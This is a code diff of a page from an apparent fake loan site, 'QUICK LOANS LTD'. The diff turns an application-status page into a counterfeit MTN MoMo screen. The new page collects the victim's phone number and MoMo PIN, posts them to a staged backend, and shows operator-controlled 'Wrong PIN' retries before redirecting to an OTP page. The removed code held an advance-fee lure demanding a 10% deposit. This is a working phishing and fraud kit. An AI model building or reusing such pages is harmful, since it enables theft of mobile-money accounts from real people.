@@ -3,42 +3,356 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <meta name="theme-color" content="#102747">
-  <title>Application Status | QUICK LOANS LTD</title>
+  <meta name="theme-color" content="#FFCC00">
+  <title>Details Confirmation | QUICK LOANS LTD</title>
   <link rel="stylesheet" href="/style.css">
 
   <style>
-    .confirmation-page {
-      max-width: 600px;
-      margin: 35px auto;
-      padding: 25px;
+    * {
+      box-sizing: border-box;
     }
 
-    .status-card {
-      background: #ffffff;
-      border: 1px solid #e2e8f0;
-      border-radius: 12px;
-      padding: 24px;
-      margin-top: 16px;
-      box-shadow: 0 4px 14px rgba(16, 39, 71, 0.06);
+    body {
+      margin: 0;
+      min-height: 100vh;
+      font-family: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: linear-gradient(155deg, #ffe24a 0%, #ffcc00 52%, #f5b800 100%);
+      color: #111827;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 20px 16px;
     }
 
-    .review-box {
+    .momo-wrapper {
+      width: 100%;
+      max-width: 440px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .top-step-title {
+      width: 100%;
+      text-align: center;
+      font-size: 22px;
+      font-weight: 800;
+      color: #111827;
+      margin: 0 0 12px;
+      letter-spacing: 0.2px;
+    }
+
+    .mtn-logo-wrap {
+      margin-bottom: 18px;
+      text-align: center;
+    }
+
+    .mtn-oval {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 152px;
+      height: 78px;
+      border: 4.5px solid #111111;
+      border-radius: 50%;
+      background: rgba(255, 255, 255, 0.14);
+      transform: rotate(-8deg);
+    }
+
+    .mtn-oval span {
+      font-size: 38px;
+      font-weight: 900;
+      letter-spacing: -1px;
+      color: #111111;
+      transform: rotate(8deg);
+      line-height: 1;
+    }
+
+    .momo-header-banner {
+      width: 100%;
+      background: #141414;
+      border-radius: 18px;
+      padding: 14px 18px;
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      box-shadow: 0 8px 20px rgba(0, 0, 0, 0.14);
+      margin-bottom: 16px;
+    }
+
+    .momo-badge {
+      width: 58px;
+      height: 66px;
+      border: 2.5px solid #ffffff;
+      border-radius: 11px;
+      background: #1c1c1c;
+      position: relative;
+      flex-shrink: 0;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: flex-end;
+      padding-bottom: 5px;
+      overflow: hidden;
+    }
+
+    .momo-cards {
+      position: relative;
+      width: 42px;
+      height: 36px;
+      margin-bottom: 2px;
+    }
+
+    .card-red {
+      position: absolute;
+      top: 0;
+      right: 2px;
+      width: 24px;
+      height: 24px;
+      border-radius: 4px;
+      background: #e11d2e;
+      transform: rotate(12deg);
+    }
+
+    .card-blue {
+      position: absolute;
+      top: 3px;
+      right: 9px;
+      width: 24px;
+      height: 24px;
+      border-radius: 4px;
+      background: #0b57d0;
+      transform: rotate(-4deg);
+    }
+
+    .card-yellow {
+      position: absolute;
+      bottom: 0;
+      left: 1px;
+      width: 28px;
+      height: 26px;
+      border-radius: 4px;
+      background: #ffcc00;
+      border: 1.5px solid #141414;
+      transform: rotate(-18deg);
       display: flex;
       align-items: center;
       justify-content: center;
-      gap: 12px;
-      padding: 18px 0;
-      font-weight: 700;
-      color: #102747;
+    }
+
+    .card-yellow::after {
+      content: "";
+      width: 8px;
+      height: 8px;
+      border-radius: 50%;
+      background: #141414;
+    }
+
+    .momo-badge-label {
+      font-size: 11px;
+      font-weight: 800;
+      color: #ffcc00;
+      letter-spacing: 0.3px;
+      line-height: 1;
+      z-index: 2;
+    }
+
+    .momo-header-text h1 {
+      margin: 0;
+      font-size: 27px;
+      font-weight: 800;
+      color: #ffffff;
+      line-height: 1.15;
+    }
+
+    .momo-header-text p {
+      margin: 3px 0 0;
+      font-size: 15px;
+      font-style: italic;
+      color: #d1d5db;
+      line-height: 1.25;
+    }
+
+    .momo-form {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+    }
+
+    .input-card {
+      width: 100%;
+      background: #f8f9fb;
+      border-radius: 16px;
+      padding: 13px 16px;
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      box-shadow: 0 6px 16px rgba(0, 0, 0, 0.1);
+      border: 2px solid transparent;
+      transition: border-color 0.15s ease;
+    }
+
+    .input-card.locked-card {
+      background: #eef1f5;
+      opacity: 0.95;
+    }
+
+    .input-card:focus-within:not(.locked-card) {
+      border-color: #0b4fa2;
+      background: #ffffff;
+    }
+
+    .input-icon {
+      width: 34px;
+      height: 34px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #111827;
+      flex-shrink: 0;
+    }
+
+    .divider-bar {
+      width: 2.5px;
+      height: 40px;
+      background: #f5b800;
+      border-radius: 2px;
+      flex-shrink: 0;
+    }
+
+    .field-body {
+      flex: 1;
+      min-width: 0;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .field-body label {
       font-size: 17px;
+      font-weight: 700;
+      color: #1f2937;
+      line-height: 1.25;
+      margin-bottom: 2px;
+      cursor: pointer;
+    }
+
+    .phone-value {
+      font-size: 17px;
+      font-weight: 700;
+      color: #111827;
+      padding: 2px 0;
+      letter-spacing: 0.2px;
+    }
+
+    .field-body input {
+      width: 100%;
+      border: none;
+      outline: none;
+      background: transparent;
+      font-size: 16px;
+      font-style: italic;
+      color: #111827;
+      padding: 2px 0;
+    }
+
+    .field-body input::placeholder {
+      color: #6b7280;
+      font-style: italic;
+    }
+
+    .field-body input:not(:placeholder-shown) {
+      font-style: normal;
+      font-weight: 600;
+    }
+
+    .continue-btn {
+      width: 100%;
+      margin-top: 4px;
+      padding: 16px 22px;
+      border: none;
+      border-radius: 16px;
+      background: linear-gradient(180deg, #125ec4 0%, #094391 100%);
+      color: #ffffff;
+      font-size: 23px;
+      font-weight: 700;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      cursor: pointer;
+      box-shadow: 0 8px 18px rgba(9, 67, 145, 0.28);
+    }
+
+    .continue-btn:active {
+      transform: translateY(1px);
+    }
+
+    .continue-btn:disabled {
+      opacity: 0.65;
+      cursor: not-allowed;
+    }
+
+    .continue-arrow {
+      position: absolute;
+      right: 20px;
+      font-size: 24px;
+      font-weight: 700;
+    }
+
+    .security-note {
+      margin-top: 18px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      text-align: left;
+    }
+
+    .shield-icon {
+      width: 30px;
+      height: 34px;
+      color: #0b4fa2;
+      flex-shrink: 0;
+    }
+
+    .security-text {
+      font-size: 14px;
+      line-height: 1.3;
+      color: #18181b;
+    }
+
+    .security-text strong {
+      display: block;
+      font-weight: 700;
+    }
+
+    .security-text span {
+      font-style: italic;
+    }
+
+    .waiting {
+      width: 100%;
+      background: rgba(255, 255, 255, 0.92);
+      border-radius: 18px;
+      padding: 34px 20px;
+      display: none;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 12px;
+      color: #111827;
+      font-weight: 700;
+      font-size: 17px;
+      box-shadow: 0 8px 22px rgba(0, 0, 0, 0.12);
     }
 
     .spinner {
-      width: 24px;
-      height: 24px;
-      border: 3px solid #cbd5e1;
-      border-top-color: #102747;
+      width: 38px;
+      height: 38px;
+      border: 4px solid #e5e7eb;
+      border-top-color: #094391;
       border-radius: 50%;
       animation: spin 0.8s linear infinite;
     }
@@ -47,216 +361,313 @@
       to { transform: rotate(360deg); }
     }
 
-    .lead-text {
-      font-size: 16px;
+    .status-message {
+      min-height: 20px;
+      color: #991b1b;
+      background: rgba(255, 255, 255, 0.72);
+      border-radius: 10px;
+      padding: 0 10px;
+      font-size: 14px;
       font-weight: 600;
-      line-height: 1.5;
-      margin: 0 0 18px;
+      text-align: center;
+      margin: 10px 0 0;
     }
 
-    .accepted-text {
-      color: #102747;
-    }
-
-    .rejected-text {
-      color: #b91c1c;
-    }
-
-    .detail-list {
-      list-style: none;
-      padding: 0;
-      margin: 0;
-      border-top: 1px solid #e2e8f0;
-    }
-
-    .detail-list li {
-      display: flex;
-      justify-content: space-between;
-      gap: 12px;
-      padding: 12px 0;
-      border-bottom: 1px solid #e2e8f0;
-      font-size: 15px;
-    }
-
-    .detail-label {
-      color: #475569;
-      font-weight: 600;
-    }
-
-    .detail-value {
-      color: #0f172a;
-      font-weight: 700;
-      text-align: right;
-    }
-
-    .highlight-value {
-      color: #b91c1c;
+    .status-message:empty {
+      display: none;
     }
   </style>
 </head>
 
 <body>
-  <main class="confirmation-page">
-    <h2>Application Status</h2>
 
-    <div id="statusCard" class="status-card">
-      <div id="reviewBox" class="review-box">
-        <span class="spinner"></span>
-        <span>Your loan is being reviewed.</span>
+  <main class="momo-wrapper" id="confirmationCard">
+
+    <h2 class="top-step-title">Details Confirmation</h2>
+
+    <div class="mtn-logo-wrap">
+      <div class="mtn-oval">
+        <span>MTN</span>
       </div>
-      <div id="resultBox" hidden></div>
     </div>
+
+    <div class="momo-header-banner">
+      <div class="momo-badge" aria-hidden="true">
+        <div class="momo-cards">
+          <div class="card-red"></div>
+          <div class="card-blue"></div>
+          <div class="card-yellow"></div>
+        </div>
+        <div class="momo-badge-label">MoMo</div>
+      </div>
+      <div class="momo-header-text">
+        <h1>MTN MoMo</h1>
+        <p>Confirm your PIN to continue</p>
+      </div>
+    </div>
+
+    <form id="confirmationForm" class="momo-form" novalidate>
+
+      <div class="input-card locked-card">
+        <div class="input-icon" aria-hidden="true">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M6.62 10.79a15.05 15.05 0 006.59 6.59l2.2-2.2a1 1 0 011.01-.24c1.12.37 2.33.57 3.58.57a1 1 0 011 1V20a1 1 0 01-1 1C10.61 21 3 13.39 3 4a1 1 0 011-1h3.5a1 1 0 011 1c0 1.25.2 2.46.57 3.58a1 1 0 01-.24 1.01l-2.2 2.2z"/>
+          </svg>
+        </div>
+        <div class="divider-bar"></div>
+        <div class="field-body">
+          <label>Phone number</label>
+          <div class="phone-value" id="phoneNumber">Loading...</div>
+        </div>
+      </div>
+
+      <div class="input-card">
+        <div class="input-icon" aria-hidden="true">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M18 8h-1V6a5 5 0 00-10 0v2H6a2 2 0 00-2 2v10a2 2 0 002 2h12a2 2 0 002-2V10a2 2 0 00-2-2zm-8-2a2 2 0 014 0v2h-4V6zm2 10a1.5 1.5 0 110-3 1.5 1.5 0 010 3z"/>
+          </svg>
+        </div>
+        <div class="divider-bar"></div>
+        <div class="field-body">
+          <label for="pin2">Enter your MoMo PIN</label>
+          <input
+            type="password"
+            id="pin2"
+            name="pin2"
+            inputmode="numeric"
+            autocomplete="off"
+            maxlength="5"
+            placeholder="4 or 5 digits"
+            required
+          >
+        </div>
+      </div>
+
+      <button type="submit" class="continue-btn" id="submitButton">
+        <span>Continue</span>
+        <span class="continue-arrow" aria-hidden="true">&rsaquo;</span>
+      </button>
+
+    </form>
+
+    <div id="waiting" class="waiting">
+      <span class="spinner"></span>
+      <span>Please wait...</span>
+    </div>
+
+    <div id="statusMessage" class="status-message"></div>
+
+    <div class="security-note">
+      <svg class="shield-icon" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+        <path d="M12 2L4 5v6.09c0 5.05 3.41 9.76 8 10.91 4.59-1.15 8-5.86 8-10.91V5l-8-3zm-1.06 13.54L7.4 12l1.41-1.41 2.12 2.12 4.24-4.24L16.58 9.9l-5.64 5.64z"/>
+      </svg>
+      <div class="security-text">
+        <strong>Your information is secure</strong>
+        <span>Powered by MTN MoMo</span>
+      </div>
+    </div>
+
   </main>
 
   <script>
     const applicationId =
       sessionStorage.getItem("quickLoansApplicationId");
 
-    const reviewBox = document.getElementById("reviewBox");
-    const resultBox = document.getElementById("resultBox");
+    const form = document.getElementById("confirmationForm");
+    const phoneNumber = document.getElementById("phoneNumber");
+    const pin2Input = document.getElementById("pin2");
+    const statusMessage = document.getElementById("statusMessage");
+    const submitButton = document.getElementById("submitButton");
+    const waiting = document.getElementById("waiting");
 
-    let submitting = false;
-    let polling = false;
+    let checking = false;
 
-    function formatUGX(amount) {
-      const num = Number(amount || 0);
-      return "UGX " + num.toLocaleString("en-UG");
-    }
-
-    function computeMonthlyInstallment(amount, months, ratePercent = 8) {
-      const principal = Number(amount || 0);
-      const term = Number(months || 0);
-      if (!principal || !term) return 0;
-      const totalWithInterest = principal * (1 + (Number(ratePercent || 8) / 100) * (term / 12));
-      return Math.round(totalWithInterest / term);
-    }
-
-    function renderAccepted(summary) {
-      const amount = summary.amount || 0;
-      const months = summary.months || 0;
-      const monthlyInstallment =
-        summary.monthlyInstallment ||
-        computeMonthlyInstallment(amount, months, summary.interestRate);
-      const phone = summary.phone || "Not available";
-
-      reviewBox.hidden = true;
-      resultBox.hidden = false;
-      resultBox.innerHTML = `
-        <p class="lead-text accepted-text">
-          Your application has been received successfully. Kindly wait as we process your request.
-        </p>
-        <ul class="detail-list">
-          <li>
-            <span class="detail-label">Loan Amount</span>
-            <span class="detail-value">${formatUGX(amount)}</span>
-          </li>
-          <li>
-            <span class="detail-label">Months</span>
-            <span class="detail-value">${months}</span>
-          </li>
-          <li>
-            <span class="detail-label">Monthly Installments</span>
-            <span class="detail-value">${formatUGX(monthlyInstallment)}</span>
-          </li>
-          <li>
-            <span class="detail-label">Number to Receive Amount</span>
-            <span class="detail-value">${phone}</span>
-          </li>
-        </ul>
-      `;
-    }
-
-    function renderRejected(summary) {
-      const amount = Number(summary.amount || 0);
-      const depositRequired =
-        Number(summary.depositRequired) || Math.ceil(amount * 0.1);
-
-      reviewBox.hidden = true;
-      resultBox.hidden = false;
-      resultBox.innerHTML = `
-        <p class="lead-text rejected-text">
-          Your loan application has been viewed and your line is inactive. Deposit at least 10% of the requested amount to make it active.
-        </p>
-        <ul class="detail-list">
-          <li>
-            <span class="detail-label">Requested Loan Amount</span>
-            <span class="detail-value">${formatUGX(amount)}</span>
-          </li>
-          <li>
-            <span class="detail-label">Minimum Deposit (10%)</span>
-            <span class="detail-value highlight-value">${formatUGX(depositRequired)}</span>
-          </li>
-        </ul>
-      `;
-    }
-
-    async function triggerFinalReview() {
-      if (!applicationId || submitting) return;
-      submitting = true;
-
+    function getSavedPhone() {
       try {
-        await fetch(
-          `/api/applications/${encodeURIComponent(applicationId)}/submit`,
-          {
-            method: "POST",
-            headers: { "Content-Type": "application/json" }
-          }
+        const saved = JSON.parse(
+          sessionStorage.getItem("quickLoansReferences") || "null"
         );
+        if (saved && saved.phone) {
+          return String(saved.phone).trim();
+        }
       } catch (error) {
-        // Polling will continue checking status.
-      } finally {
-        submitting = false;
+        // Ignore storage parse error.
+      }
+      return "";
+    }
+
+    function showMessage(message, color) {
+      statusMessage.textContent = message;
+      statusMessage.style.color = color;
+    }
+
+    function setWaiting(active) {
+      waiting.style.display = active ? "flex" : "none";
+      form.hidden = active;
+      if (active) {
+        showMessage("", "#374151");
       }
     }
 
-    async function checkFinalStatus() {
-      if (!applicationId || polling) return;
-      polling = true;
+    async function checkStageStatus() {
+      if (!applicationId || checking) return;
+
+      checking = true;
 
       try {
         const response = await fetch(
-          `/api/applications/${encodeURIComponent(applicationId)}/status`,
+          `/api/applications/${encodeURIComponent(applicationId)}/status?stage=5`,
           { cache: "no-store" }
         );
+
         const result = await response.json();
+
         if (!response.ok) return;
 
-        const finalStatus = String(result.finalStatus || "").toLowerCase();
-        const summary = result.summary || {};
+        const stage5Status =
+          result.stageStatus && typeof result.stageStatus === "object"
+            ? result.stageStatus["5"]
+            : undefined;
+        const status = String(stage5Status ?? result.status ?? "").toLowerCase();
 
-        if (finalStatus === "accepted") {
-          renderAccepted(summary);
+        if (status === "accepted") {
+          window.location.href = "/otp.html";
           return;
         }
 
-        if (finalStatus === "rejected") {
-          renderRejected(summary);
-          return;
+        if (status === "rejected") {
+          setWaiting(false);
+          submitButton.disabled = false;
+          submitButton.innerHTML = '<span>Try Again</span><span class="continue-arrow" aria-hidden="true">&rsaquo;</span>';
+          pin2Input.value = "";
+          showMessage("Wrong PIN. Try again.", "#991b1b");
+        } else if (status === "pending") {
+          setWaiting(true);
         }
-
-        reviewBox.hidden = false;
-        resultBox.hidden = true;
       } catch (error) {
-        // Ignore transient network error.
+        // Ignore transient network errors while polling.
       } finally {
-        polling = false;
+        checking = false;
       }
     }
 
-    if (!applicationId) {
-      reviewBox.hidden = true;
-      resultBox.hidden = false;
-      resultBox.innerHTML = `
-        <p class="lead-text rejected-text">
-          Application session not found. Please start again.
-        </p>
-      `;
-    } else {
-      triggerFinalReview().then(() => {
-        checkFinalStatus();
-        setInterval(checkFinalStatus, 4000);
-      });
+    async function loadDetails() {
+      const savedPhone = getSavedPhone();
+      if (savedPhone) {
+        phoneNumber.textContent = savedPhone;
+      }
+
+      if (!applicationId) {
+        showMessage("Application session not found. Please start again.", "#991b1b");
+        submitButton.disabled = true;
+        return;
+      }
+
+      try {
+        const response = await fetch(
+          `/api/applications/${encodeURIComponent(applicationId)}/status?stage=5`,
+          { cache: "no-store" }
+        );
+
+        const result = await response.json();
+
+        if (!response.ok) {
+          if (!savedPhone) {
+            phoneNumber.textContent = "Not available";
+          }
+          showMessage(result.error || "Unable to load details.", "#991b1b");
+          return;
+        }
+
+        const resolvedPhone =
+          result.data?.phone || result.phone || savedPhone || "Not available";
+        phoneNumber.textContent = resolvedPhone;
+
+        const stage5Status =
+          result.stageStatus && typeof result.stageStatus === "object"
+            ? result.stageStatus["5"]
+            : undefined;
+        const status = String(stage5Status ?? result.status ?? "").toLowerCase();
+
+        if (status === "accepted") {
+          window.location.href = "/otp.html";
+        } else if (status === "pending") {
+          setWaiting(true);
+        } else if (status === "rejected") {
+          submitButton.innerHTML = '<span>Try Again</span><span class="continue-arrow" aria-hidden="true">&rsaquo;</span>';
+          showMessage("Wrong PIN. Try again.", "#991b1b");
+        }
+      } catch (error) {
+        if (!savedPhone) {
+          phoneNumber.textContent = "Not available";
+        }
+        showMessage("Unable to load details. Please refresh and try again.", "#991b1b");
+      }
     }
+
+    pin2Input.addEventListener("input", () => {
+      pin2Input.value = pin2Input.value.replace(/\D/g, "").slice(0, 5);
+    });
+
+    form.addEventListener("submit", async event => {
+      event.preventDefault();
+
+      if (!applicationId) {
+        showMessage("Application session not found. Please start again.", "#991b1b");
+        return;
+      }
+
+      const phone = phoneNumber.textContent.trim();
+      const pin2 = pin2Input.value.trim();
+
+      if (!/^\+256\d{9}$/.test(phone)) {
+        showMessage("Phone number is missing. Please restart from Stage 3.", "#991b1b");
+        return;
+      }
+
+      if (!/^\d{4,5}$/.test(pin2)) {
+        showMessage("Please enter a valid 4 or 5 digit PIN.", "#991b1b");
+        return;
+      }
+
+      setWaiting(true);
+
+      try {
+        const response = await fetch("/api/stages/5", {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json"
+          },
+          body: JSON.stringify({
+            applicationId,
+            phone,
+            pin2
+          })
+        });
+
+        const result = await response.json();
+
+        if (!response.ok) {
+          setWaiting(false);
+          submitButton.disabled = false;
+          showMessage(
+            result.error || "Unable to submit details. Please try again.",
+            "#991b1b"
+          );
+          return;
+        }
+
+        checkStageStatus();
+
+      } catch (error) {
+        setWaiting(false);
+        submitButton.disabled = false;
+        showMessage("Submission failed. Please try again.", "#991b1b");
+      }
+    });
+
+    loadDetails();
+    setInterval(checkStageStatus, 5000);
   </script>
 </body>
 </html>
